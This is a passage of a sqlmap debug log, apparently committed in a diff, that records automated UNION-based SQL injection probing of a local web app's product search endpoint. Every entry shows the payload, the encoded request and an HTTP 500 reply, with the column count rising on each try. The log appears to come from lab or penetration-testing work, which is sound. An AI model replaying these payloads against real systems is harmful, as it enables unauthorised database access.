+GET /rest/products/search?q=-6930%25%27%20UNION%20ALL%20SELECT%204502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502%2C4502--%20PFHL HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -5713%' UNION ALL SELECT 9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525,9525-- QLBD
+[09:55:28] [TRAFFIC OUT] HTTP request [#129]:
+GET /rest/products/search?q=-5713%25%27%20UNION%20ALL%20SELECT%209525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525%2C9525--%20QLBD HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -6738%' UNION ALL SELECT 4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829,4829-- LCac
+[09:55:28] [TRAFFIC OUT] HTTP request [#130]:
+GET /rest/products/search?q=-6738%25%27%20UNION%20ALL%20SELECT%204829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829%2C4829--%20LCac HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -2993%' UNION ALL SELECT 8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148,8148-- sTKq
+[09:55:28] [TRAFFIC OUT] HTTP request [#131]:
+GET /rest/products/search?q=-2993%25%27%20UNION%20ALL%20SELECT%208148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148%2C8148--%20sTKq HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -2785%' UNION ALL SELECT 7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603,7603-- MUbp
+[09:55:28] [TRAFFIC OUT] HTTP request [#132]:
+GET /rest/products/search?q=-2785%25%27%20UNION%20ALL%20SELECT%207603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603%2C7603--%20MUbp HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -3891%' UNION ALL SELECT 5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482,5482-- fErx
+[09:55:28] [TRAFFIC OUT] HTTP request [#133]:
+GET /rest/products/search?q=-3891%25%27%20UNION%20ALL%20SELECT%205482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482%2C5482--%20fErx HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -2418%' UNION ALL SELECT 9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642,9642-- guHn
+[09:55:28] [TRAFFIC OUT] HTTP request [#134]:
+GET /rest/products/search?q=-2418%25%27%20UNION%20ALL%20SELECT%209642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642%2C9642--%20guHn HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -9436%' UNION ALL SELECT 3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281,3281-- nHSX
+[09:55:28] [TRAFFIC OUT] HTTP request [#135]:
+GET /rest/products/search?q=-9436%25%27%20UNION%20ALL%20SELECT%203281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281%2C3281--%20nHSX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -6270%' UNION ALL SELECT 2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309,2309-- QFwn
+[09:55:28] [TRAFFIC OUT] HTTP request [#136]:
+GET /rest/products/search?q=-6270%25%27%20UNION%20ALL%20SELECT%202309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309%2C2309--%20QFwn HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -3152%' UNION ALL SELECT 3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190,3190-- lFWk
+[09:55:28] [TRAFFIC OUT] HTTP request [#137]:
+GET /rest/products/search?q=-3152%25%27%20UNION%20ALL%20SELECT%203190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190%2C3190--%20lFWk HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -9510%' UNION ALL SELECT 1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113,1113-- TcHI
+[09:55:28] [TRAFFIC OUT] HTTP request [#138]:
+GET /rest/products/search?q=-9510%25%27%20UNION%20ALL%20SELECT%201113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113%2C1113--%20TcHI HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -1875%' UNION ALL SELECT 9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448-- KQaz
+[09:55:28] [TRAFFIC OUT] HTTP request [#139]:
+GET /rest/products/search?q=-1875%25%27%20UNION%20ALL%20SELECT%209448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448--%20KQaz HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -4417%' UNION ALL SELECT 1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738,1738-- ecHi
+[09:55:28] [TRAFFIC OUT] HTTP request [#140]:
+GET /rest/products/search?q=-4417%25%27%20UNION%20ALL%20SELECT%201738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738%2C1738--%20ecHi HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -9135%' UNION ALL SELECT 4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442,4442-- NwuI
+[09:55:28] [TRAFFIC OUT] HTTP request [#141]:
+GET /rest/products/search?q=-9135%25%27%20UNION%20ALL%20SELECT%204442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442%2C4442--%20NwuI HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -5350%' UNION ALL SELECT 2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847,2847-- nHEz
+[09:55:28] [TRAFFIC OUT] HTTP request [#142]:
+GET /rest/products/search?q=-5350%25%27%20UNION%20ALL%20SELECT%202847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847%2C2847--%20nHEz HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [PAYLOAD] -3437%' UNION ALL SELECT 9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681,9681-- AuJg
+[09:55:28] [TRAFFIC OUT] HTTP request [#143]:
+GET /rest/products/search?q=-3437%25%27%20UNION%20ALL%20SELECT%209681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681%2C9681--%20AuJg HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:28] [INFO] testing 'Generic UNION query (NULL) - 41 to 60 columns'
+[09:55:28] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- phfn
+[09:55:28] [TRAFFIC OUT] HTTP request [#144]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20phfn HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- XSDR
+[09:55:29] [TRAFFIC OUT] HTTP request [#145]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20XSDR HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- RAsL
+[09:55:29] [TRAFFIC OUT] HTTP request [#146]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20RAsL HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- idfD
+[09:55:29] [TRAFFIC OUT] HTTP request [#147]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20idfD HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- nEYB
+[09:55:29] [TRAFFIC OUT] HTTP request [#148]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20nEYB HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- AwPP
+[09:55:29] [TRAFFIC OUT] HTTP request [#149]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20AwPP HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- nlKV
+[09:55:29] [TRAFFIC OUT] HTTP request [#150]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20nlKV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- DOqB
+[09:55:29] [TRAFFIC OUT] HTTP request [#151]:
+GET /rest/products/search?q=apple%25%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL--%20DOqB HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:29] [PAYLOAD] apple%' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- BOWN
+[09:55:29] [TRAFFIC OUT] HTTP request [#152]:
